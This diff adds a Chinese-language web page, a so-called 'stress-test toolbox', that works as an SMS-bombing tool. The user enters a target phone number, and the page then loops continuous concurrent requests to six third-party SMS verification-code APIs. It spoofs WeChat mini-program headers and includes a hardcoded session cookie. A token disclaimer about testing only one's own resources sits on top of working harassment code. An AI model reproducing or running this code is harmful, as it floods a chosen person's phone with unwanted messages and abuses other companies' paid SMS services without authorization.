@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>测压工具箱 - 自定义线程版</title>
+    <style>
+        /* 原有样式保持不变 */
+        .alert {
+            background: #FFEEEE;
+            border: 1px solid #FF6B6B;
+            padding: 12px;
+        }
+        body {
+            font-family: "Microsoft YaHei", sans-serif;
+            background: #F5F5F5;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+        }
+        .card {
+            background: white;
+            border-radius: 20px;
+            padding: 25px;
+            width: 90%;
+            max-width: 400px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.1);
+        }
+        .header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .header h1 {
+            font-size: 22px;
+            color: #333;
+            margin-bottom: 8px;
+        }
+        .header p {
+            color: #666;
+            font-size: 14px;
+        }
+        .input-group {
+            margin-bottom: 16px;
+        }
+        .input-group label {
+            display: block;
+            margin-bottom: 6px;
+            color: #555;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #DDD;
+            border-radius: 16px;
+            font-size: 15px;
+        }
+        .btn-group {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 16px; /* 新增：给按钮组添加底部间距 */
+        }
+        .btn {
+            flex: 1;
+            padding: 12px;
+            border: none;
+            border-radius: 16px;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        .start-btn {
+            background: #007AFF;
+            color: white;
+        }
+        .stop-btn {
+            background: #FF3B30;
+            color: white;
+            display: none;
+        }
+        .music-btn {
+            background: #9C27B0;
+            color: white;
+            margin-top: 12px; /* 新增：音乐按钮顶部间距 */
+        }
+        .response-area {
+            margin-top: 20px;
+            border: 1px solid #DDD;
+            border-radius: 12px;
+            padding: 15px;
+            min-height: 120px;
+            background: #FFF;
+            color: #333;
+            overflow-y: auto;
+            font-size: 14px;
+        }
+        .api1 { color: #007AFF; }
+        .api2 { color: #00CC66; }
+        .api3 { color: #9C27B0; }
+        .api4 { color: #FF9500; }
+        .api5 { color: #5856D6; }
+        .api6 { color: #E64398; }
+        .error { color: #FF3B30; }
+        .footer {
+            margin-top: 20px;
+            color: #007AFF;
+            font-size: 13px;
+            text-align: center;
+        }
+    </style>
+    <script src="js/jq.js"></script>
+</head>
+<body id="v1">
+    <div id="v2" class="card">
+        <div id="v3" class="header">
+            <h1 id="v4">欢迎使用测压工具箱v1.0整合私人订制测试版</h1>
+            <p id="v5">此版本由沈安制作，仅供交给部分用户测试使用🎉🎉· 此版本由6个接口进行请求（GET/POST）</p>
+        </div>
+        <div id="v6" class="alert">
+            ⚠️ 重要警告：
+            <br id="v7"> 1. 浏览器默认限制同一域名并发连接（通常6个），设置过高可能导致请求阻塞
+            <br id="v8"> 2. 5-10线程可能触发服务器反爬机制，导致IP封禁
+            <br id="v9"> 3. 仅允许测试自有资源，违法使用需承担法律责任
+            <br id="v10"> 4. 高频请求会消耗大量网络资源，建议谨慎使用
+        </div>
+        
+        <!-- 新增音乐播放按钮 -->
+        <button class="btn music-btn" id="musicBtn">播放音乐 - 七里香（女声版）</button>
+        <audio id="musicPlayer" preload="none">
+            <source src="qlx.mp3" type="audio/mpeg">
+            您的浏览器不支持音频播放
+        </audio>
+        
+        <div id="v11" class="input-group">
+            <label id="v12" for="phone">目标手机号</label>
+            <input type="text" id="phone" placeholder="输入11位手机号">
+        </div>
+        <div id="v13" class="input-group">
+            <label id="v14" for="threads">单接口并发数（5-10，注意浏览器限制）</label>
+            <input type="number" id="threads" value="5" min="5" max="10">
+        </div>
+        <div id="v15" class="btn-group">
+            <button class="btn start-btn" id="startBtn">开始持续发送</button>
+            <button class="btn stop-btn" id="stopBtn">停止发送</button>
+        </div>
+        <div class="response-area" id="responseBox">
+            （点击「开始」后显示实时响应）
+        </div>
+    </div>
+    <div id="v16" class="footer">
+        此工具箱仅供内部测试参考学习，请勿用于违法行为，违者一切责任由你本人承担（使用代表你同意此规则） · 沈安制作🎉🎉2025
+    </div>
+    <script>
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        const phoneInput = document.getElementById('phone');
+        const threadsInput = document.getElementById('threads');
+        const responseBox = document.getElementById('responseBox');
+        // 新增音乐相关元素
+        const musicBtn = document.getElementById('musicBtn');
+        const musicPlayer = document.getElementById('musicPlayer');
+        
+        // 音乐播放控制逻辑
+        let isPlaying = false;
+        musicBtn.addEventListener('click', () => {
+            if (isPlaying) {
+                musicPlayer.pause();
+                musicBtn.textContent = '播放音乐 - 七里香（女声版）';
+            } else {
+                musicPlayer.play().catch(err => {
+                    alert('播放失败：' + err.message + '，请检查文件路径是否正确');
+                });
+                musicBtn.textContent = '暂停音乐 - 七里香（女声版）';
+            }
+            isPlaying = !isPlaying;
+        });
+        
+        // 原有API配置和逻辑保持不变
+        const APIS = [
+            {
+                name: 'API1',
+                url: 'https://api.jyeyw.com/api/comm/send_code',
+                method: 'POST',
+                paramKey: 'phone',
+                extraParams: {
+                    code: '',
+                    ls_name: '',
+                    msn: '',
+                    password: '',
+                    repassword: '',
+                    user_name: '',
+                    province: '0',
+                    city: '0',
+                    district: '0',
+                    addr: '',
+                    user_rank: '2',
+                    tuijian_code: 'undefined'
+                },
+                headers: {
+                    'Host': 'api.jyeyw.com',
+                    'Connection': 'keep-alive',
+                    'content-type': 'application/x-www-form-urlencoded',
+                    'Token': '',
+                    'Domains': 'Mini',
+                    'DeviceId': '17442214819672952600',
+                    'charset': 'utf-8',
+                    'Referer': 'https://servicewechat.com/wx0e90a2ed53ef06ec/177/page-frame.html',
+                    'User-Agent': 'Mozilla/5.0 (Linux; Android 10; SM-S9280 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340043 MMWEBSDK/20240802 MMWEBID/4530 MicroMessenger/8.0.53.2740(0x2800353F) WeChat/arm64 Weixin NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android',
+                    'Accept-Encoding': 'gzip, deflate, br'
+                }
+            },
+            {
+                name: 'API2',
+                url: 'https://worker-api.zhixiangxin.com.cn/sendSmsCode',
+                method: 'GET',
+                paramKey: 'phone',
+                extraParams: { tenantId: 'T0001' },
+                headers: {
+                    'Host': 'worker-api.zhixiangxin.com.cn',
+                    'Connection': 'keep-alive',
+                    'content-type': 'application/json',
+                    'charset': 'utf-8',
+                    'Referer': 'https://servicewechat.com/wx26eed85476139f9c/13/page-frame.html',
+                    'User-Agent': 'Mozilla/5.0 (Linux; Android 10; SM-S9280 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/138.0.7204.157 Mobile Safari/537.36 XWEB/1380055 MMWEBSDK/20240802 MMWEBID/4530 MicroMessenger/8.0.53.2740(0x2800353F) WeChat/arm64 Weixin NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android'
+                }
+            },
+            {
+                name: 'API3',
+                url: 'https://zf.zservice.com.cn/weChat/weChat/getSmsCode',
+                method: 'POST',
+                paramKey: 'phoneNumber',
+                headers: {
+                    'Host': 'zf.zservice.com.cn',
+                    'Connection': 'keep-alive',
+                    'content-type': 'application/json',
+                    'charset': 'utf-8',
+                    'Referer': 'https://servicewechat.com/wx48a8abb5c84baf7c/10/page-frame.html',
+                    'User-Agent': 'Mozilla/5.0 (Linux; Android 10; SM-S9280 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/138.0.7204.157 Mobile Safari/537.36 XWEB/1380055 MMWEBSDK/20240802 MMWEBID/4530 MicroMessenger/8.0.53.2740(0x2800353F) WeChat/arm64 Weixin NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android'
+                }
+            },
+            {
+                name: 'API4',
+                url: 'https://ylz.yimitongxun.com/mp/sendSmsCode',
+                method: 'POST',
+                paramKey: 'mobile',
+                headers: {
+                    'Host': 'ylz.yimitongxun.com',
+                    'Connection': 'keep-alive',
+                    'content-type': 'application/json',
+                    'charset': 'utf-8',
+                    'Token': '',
+                    'Referer': 'https://servicewechat.com/wx9ebdcac23b1d3331/6/page-frame.html',
+                    'User-Agent': 'Mozilla/5.0 (Linux; Android 10; SM-S9280 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/138.0.7204.157 Mobile Safari/537.36 XWEB/1380055 MMWEBSDK/20240802 MMWEBID/4530 MicroMessenger/8.0.53.2740(0x2800353F) WeChat/arm64 Weixin NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android',
+                    'Accept-Encoding': 'gzip, deflate, br'
+                }
+            },
+            {
+                name: 'API5',
+                url: 'https://api.kaisuokuai.com/app/verificationCode_get',
+                method: 'POST',
+                paramKey: 'phoneNumber',
+                extraParams: { client: 'wx' },
+                headers: {
+                    'Host': 'api.kaisuokuai.com',
+                    'Connection': 'keep-alive',
+                    'content-type': 'application/json',
+                    'charset': 'utf-8',
+                    'Authorization': '',
+                    'cookie': 'connect.sid=s%3AIbS7IuBZZwIYVNBeFPh7W8embujXP4Hb.TfiVkRSE4Gf4XtB%2BSWyt17fn8HudUjg4S0zY8L%2B06ZM',
+                    'appid': 'wx2a261f9ad7577c46',
+                    'Referer': 'https://servicewechat.com/wx2a261f9ad7577c46/2/page-frame.html',
+                    'User-Agent': 'Mozilla/5.0 (Linux; Android 10; SM-S9280 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/138.0.7204.157 Mobile Safari/537.36 XWEB/1380055 MMWEBSDK/20240802 MMWEBID/4530 MicroMessenger/8.0.53.2740(0x2800353F) WeChat/arm64 Weixin NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android',
+                    'Accept-Encoding': 'gzip, deflate, br'
+                }
+            },
+            {
+                name: 'API6',
+                url: 'https://dingdangyjh.com/mallapi/phone/code',
+                method: 'GET',
+                paramKey: 'phone',
+                extraParams: { type: '1' },
+                headers: {
+                    'Host': 'dingdangyjh.com',
+                    'Connection': 'keep-alive',
+                    'client-type': 'MA',
+                    'app-id': 'wx6cc750915d812602',
+                    'tenant-id': '1',
+                    'third-session': 'df764f5f-dcbb-4edb-a8af-5f5315966583',
+                    'content-type': 'application/json',
+                    'charset': 'utf-8',
+                    'Referer': 'https://servicewechat.com/wx6cc750915d812602/97/page-frame.html',
+                    'User-Agent': 'Mozilla/5.0 (Linux; Android 10; SM-S9280 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/130.0.6723.103 Mobile Safari/537.36 XWEB/1300473 MMWEBSDK/20240802 MMWEBID/4530 MicroMessenger/8.0.53.2740(0x2800353F) WeChat/arm64 Weixin NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android',
+                    'Accept-Encoding': 'gzip, deflate, br'
+                }
+            }
+        ];
+        let isRunning = false;
+        let batchCount = 0;
+        
+        function buildRequestOptions(api, phone) {
+            const options = {
+                method: api.method,
+                headers: api.headers,
+                mode: 'cors'
+            };
+            if (api.method === 'GET') {
+                const params = new URLSearchParams();
+                params.append(api.paramKey, phone);
+                if (api.extraParams) {
+                    Object.entries(api.extraParams).forEach(([key, value]) => {
+                        params.append(key, value);
+                    });
+                }
+                return {
+                    url: `${api.url}?${params.toString()}`,
+                    options: options
+                };
+            } else if (api.method === 'POST') {
+                const body = { [api.paramKey]: phone };
+                if (api.extraParams) {
+                    Object.assign(body, api.extraParams);
+                }
+                const contentType = api.headers['content-type'] || api.headers['Content-Type'];
+                if (contentType === 'application/x-www-form-urlencoded') {
+                    const formData = new URLSearchParams();
+                    Object.entries(body).forEach(([key, value]) => {
+                        formData.append(key, value);
+                    });
+                    options.body = formData;
+                } else {
+                    options.body = JSON.stringify(body);
+                }
+                return {
+                    url: api.url,
+                    options: options
+                };
+            }
+        }
+        
+        function sendBatch(phone, threadCount) {
+            const requests = [];
+            APIS.forEach(api => {
+                for (let i = 0; i < threadCount; i++) {
+                    const { url, options } = buildRequestOptions(api, phone);
+                    const req = fetch(url, options)
+                        .then(res => {
+                            return res.text().then(text => ({
+                                api: api.name,
+                                status: res.status,
+                                content: text
+                            }));
+                        })
+                        .catch(err => ({
+                            api: api.name,
+                            error: err.message
+                        }));
+                    requests.push(req);
+                }
+            });
+            return Promise.all(requests);
+        }
+        
+        function loopSend(phone, threadCount) {
+            if (!isRunning) return;
+            batchCount++;
+            sendBatch(phone, threadCount)
+                .then(responses => {
+                    const batchInfo = responses.map(resp => {
+                        if (resp.error) {
+                            return `<span class="error">[${resp.api}] 失败：${resp.error.slice(0, 30)}...</span>`;
+                        } else {
+                            return `<span class="${resp.api.toLowerCase()}">[${resp.api}] 状态：${resp.status}，响应：${resp.content.slice(0, 50)}...</span>`;
+                        }
+                    }).join('<br>');
+                    responseBox.innerHTML += `<div>批次${batchCount}：${batchInfo}</div>`;
+                    responseBox.scrollTop = responseBox.scrollHeight;
+                    loopSend(phone, threadCount);
+                })
+                .catch(err => {
+                    responseBox.innerHTML += `<div class="error">批次${batchCount} 异常：${err}</div>`;
+                    if (isRunning) {
+                        loopSend(phone, threadCount);
+                    }
+                });
+        }
+        
+        startBtn.addEventListener('click', () => {
+            const phone = phoneInput.value.trim();
+            const threadCount = parseInt(threadsInput.value);
+            if (!/^1\d{10}$/.test(phone)) {
+                alert('请输入有效的11位手机号！');
+                return;
+            }
+            if (threadCount < 5 || threadCount > 10) {
+                alert('并发数必须在5-10之间！');
+                return;
+            }
+            isRunning = true;
+            batchCount = 0;
+            responseBox.innerHTML = '开始持续发送请求...<br>';
+            startBtn.style.display = 'none';
+            stopBtn.style.display = 'block';
+            loopSend(phone, threadCount);
+        });
+        
+        stopBtn.addEventListener('click', () => {
+            isRunning = false;
+            startBtn.style.display = 'block';
+            stopBtn.style.display = 'none';
+            responseBox.innerHTML += '<div style="color: #FF9500;">已停止持续发送</div>';
+        });
+    </script>
+</body>
+</html>
